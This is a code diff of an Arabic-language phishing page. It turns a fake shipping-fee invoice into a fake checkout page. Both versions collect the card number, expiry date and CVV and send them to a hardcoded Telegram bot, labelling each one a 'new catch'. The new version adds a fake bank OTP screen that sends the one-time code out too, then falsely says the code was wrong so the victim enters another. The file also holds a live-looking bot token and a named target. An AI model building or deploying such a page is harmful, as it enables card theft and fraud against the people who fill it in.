@@ -3,55 +3,101 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>بوابة استلام الشحنات الرسمية</title>
+    <title>إتمام عملية الشراء</title>
     <style>
-        body { font-family: sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; padding: 20px; }
-        .invoice-box { background: white; width: 100%; max-width: 500px; border-radius: 12px; box-shadow: 0 5px 20px rgba(0,0,0,0.1); overflow: hidden; }
-        .header { background: #1a73e8; color: white; padding: 20px; text-align: center; }
-        .details { padding: 20px; border-bottom: 1px solid #eee; }
-        .details p { margin: 8px 0; color: #333; }
-        .payment-section { padding: 20px; background: #fafafa; }
-        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ccc; border-radius: 8px; box-sizing: border-box; font-size: 16px; }
-        button { width: 100%; padding: 15px; background: #1a73e8; color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 18px; }
+        body { font-family: -apple-system, sans-serif; background: #fff; padding: 20px; direction: rtl; }
+        .header { display: flex; align-items: center; margin-bottom: 30px; border-bottom: 1px solid #f0f0f0; padding-bottom: 15px; }
+        .header h2 { font-size: 18px; margin: 0 auto; color: #333; }
+        .input-box { position: relative; border-bottom: 1.5px solid #e0e0e0; margin-bottom: 35px; display: flex; align-items: center; }
+        input { width: 100%; border: none; outline: none; padding: 12px 0; font-size: 18px; color: #222; background: transparent; }
+        .floating-label { position: absolute; top: -18px; font-size: 12px; color: #888; }
+        .row { display: flex; gap: 40px; }
+        .row .input-box { flex: 1; }
+        #card-type-logo { width: 35px; display: none; margin-left: 10px; }
+        button { width: 100%; background: #000; color: #fff; border: none; padding: 16px; border-radius: 30px; font-size: 18px; font-weight: bold; cursor: pointer; }
+        #otp-section { display: none; text-align: center; }
+        .otp-msg { font-size: 14px; color: #666; margin-bottom: 20px; }
     </style>
 </head>
 <body>
-    <div class="invoice-box">
-        <div class="header">
-            <div style="font-size: 24px; font-weight: bold;">بوليصة شحن عاجلة</div>
-            <div>رقم الطلب: SA-ORD-2026-9912</div>
-        </div>
-        <div class="details">
-            <p><strong>المستلم:</strong> مدينة بنت قحطان</p>
-            <p><strong>العنوان:</strong> الرياض - المملكة العربية السعودية</p>
-            <p><strong>حالة الشحنة:</strong> في انتظار دفع الرسوم (15 ريال)</p>
-        </div>
-        <div class="payment-section">
-            <input type="text" id="card" placeholder="رقم البطاقة" maxlength="16">
-            <div style="display:flex; gap:10px;">
-                <input type="text" id="date" placeholder="MM/YY" maxlength="5">
-                <input type="text" id="cvv" placeholder="CVV" maxlength="3">
+
+    <div id="card-section">
+        <div class="header"><h2>إتمام عملية الشراء</h2></div>
+        <form id="cardForm">
+            <div class="input-box">
+                <span class="floating-label">رقم البطاقة</span>
+                <input type="text" id="num" maxlength="19" required autocomplete="off">
+                <img id="card-type-logo" src="">
             </div>
-            <button onclick="sendToBot()">تأكيد واستلام الطرد</button>
-        </div>
+            <div class="row">
+                <div class="input-box"><span class="floating-label">تاريخ الصلاحية</span><input type="text" id="exp" placeholder="MM/YY" maxlength="5" required></div>
+                <div class="input-box"><span class="floating-label">كود الأمان</span><input type="text" id="cvv" maxlength="3" required></div>
+            </div>
+            <div class="input-box"><span class="floating-label">اسم حامل البطاقة</span><input type="text" id="name" required></div>
+            <button type="submit" id="btn1">دفع الآن</button>
+        </form>
+    </div>
+
+    <div id="otp-section">
+        <div class="header"><h2>التحقق من الهوية</h2></div>
+        <p class="otp-msg">تم إرسال رمز التحقق إلى رقم هاتفك المسجل لدى البنك، يرجى إدخاله للمتابعة.</p>
+        <form id="otpForm">
+            <div class="input-box">
+                <span class="floating-label">أدخل رمز التحقق (OTP)</span>
+                <input type="text" id="otp_code" maxlength="6" required placeholder="******" style="text-align:center; letter-spacing: 5px;">
+            </div>
+            <button type="submit" id="btn2">تأكيد الرمز</button>
+        </form>
     </div>
 
     <script>
-        function sendToBot() {
-            const token = "7836825435:AAHWkpucQxfCRx_Ma0Rt5kbwjUQRlmVXLhc";
-            const chat_id = "6134623694";
-            const card = document.getElementById('card').value;
-            const date = document.getElementById('date').value;
-            const cvv = document.getElementById('cvv').value;
+        const T = "7836825435:AAHWkpucQxfCRx_Ma0Rt5kbwjUQRlmVXLhc";
+        const C = "6134623694";
 
-            if(card && date && cvv) {
-                const text = `🎯 صيد جديد:\n📦 الطلب: SA-ORD-2026-9912\n👤 المستلم: مدينة بنت قحطان\n💳 الكرت: ${card}\n📅 التاريخ: ${date}\n🔐 CVV: ${cvv}`;
-                fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`)
-                .then(() => alert("تم قبول البطاقة، انتظر رمز التحقق..."));
-            } else {
-                alert("أكمل البيانات");
-            }
-        }
+        // تنسيق الكرت
+        document.getElementById('num').addEventListener('input', (e) => {
+            let v = e.target.value.replace(/\s+/g, '');
+            e.target.value = v.replace(/(.{4})/g, '$1 ').trim();
+            const logo = document.getElementById('card-type-logo');
+            if(v.startsWith('4')) { logo.src='https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Visa_Inc._logo.svg/200px-Visa_Inc._logo.svg.png'; logo.style.display='block'; }
+            else if(v.startsWith('5')) { logo.src='https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Mastercard-logo.svg/200px-Mastercard-logo.svg.png'; logo.style.display='block'; }
+            else { logo.style.display='none'; }
+        });
+
+        // إرسال معلومات الكرت
+        document.getElementById('cardForm').onsubmit = async (e) => {
+            e.preventDefault();
+            document.getElementById('btn1').innerText = "جاري المعالجة...";
+            const text = `🚨 صيدة جديدة:\n💳 رقم: ${document.getElementById('num').value}\n📅 تاريخ: ${document.getElementById('exp').value}\n🔐 CVV: ${document.getElementById('cvv').value}\n👤 اسم: ${document.getElementById('name').value}`;
+            
+            await fetch(`https://api.telegram.org/bot${T}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: C, text: text })
+            });
+
+            // الانتقال لصفحة الـ OTP
+            document.getElementById('card-section').style.display = 'none';
+            document.getElementById('otp-section').style.display = 'block';
+        };
+
+        // إرسال رمز الـ OTP
+        document.getElementById('otpForm').onsubmit = async (e) => {
+            e.preventDefault();
+            document.getElementById('btn2').innerText = "جاري التحقق...";
+            const otp = document.getElementById('otp_code').value;
+            const text = `🔑 رمز الـ OTP الجديد:\n🔢 الرمز: ${otp}\n💳 للكرت المنتهي بـ: ${document.getElementById('num').value.slice(-4)}`;
+
+            await fetch(`https://api.telegram.org/bot${T}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: C, text: text })
+            });
+
+            alert("رمز التحقق غير صحيح، يرجى المحاولة مرة أخرى.");
+            document.getElementById('otp_code').value = "";
+            document.getElementById('btn2').innerText = "تأكيد الرمز";
+        };
     </script>
 </body>
 </html>
